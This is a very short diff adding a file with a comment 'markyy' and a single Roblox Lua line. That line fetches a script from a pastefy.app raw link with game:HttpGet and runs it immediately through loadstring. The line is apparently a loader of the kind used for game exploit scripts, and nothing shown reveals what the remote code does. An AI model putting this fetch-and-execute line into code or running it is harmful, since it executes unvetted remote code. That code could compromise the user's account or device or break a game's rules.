@@ -1,0 +1,2 @@
+# markyy
+loadstring(game:HttpGet("https://pastefy.app/uTHc6xbe/raw"))()
